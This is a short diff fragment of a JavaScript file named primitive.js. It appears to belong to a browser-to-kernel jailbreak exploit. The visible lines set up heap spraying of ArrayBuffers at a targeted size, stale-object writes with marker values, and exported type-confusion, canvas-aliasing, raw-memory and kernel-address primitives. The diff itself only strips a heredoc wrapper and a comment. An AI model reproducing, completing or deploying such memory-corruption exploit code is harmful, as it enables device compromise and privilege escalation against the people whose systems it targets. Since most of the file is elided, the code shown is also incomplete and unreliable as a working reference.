@@ -1,4 +1,3 @@
-cat << 'EOF' > primitive.js
 (function (global) {
   'use strict';
 
@@ -187,7 +186,6 @@ cat << 'EOF' > primitive.js
     var MARK = 111.110011; 
     try { prim.writePropTo('stale', 'lineWidth', MARK); prim.writePropTo('stale', 'globalAlpha', MARK); prim.writeTransformTo('stale', [MARK,MARK,MARK,MARK,MARK,MARK]); } catch (e) {}
 
-    // Targeted 4608 Spray
     var SPRAY_COUNT = 512; var TARGET_SIZE = 4608;
     this.sprayArrayBuffers = [];
     try {
@@ -247,4 +245,3 @@ cat << 'EOF' > primitive.js
 
   global.JBPrimitive = { CFG: CFG, JbNotReady: JbNotReady, KBAddr: KBAddr, createKernelP: createKernelP, TypeConfusionPrimitive: TypeConfusionPrimitive, CanvasAliasPrimitive: CanvasAliasPrimitive, RawMemory: RawMemory };
 })(typeof window !== 'undefined' ? window : globalThis);
-EOF
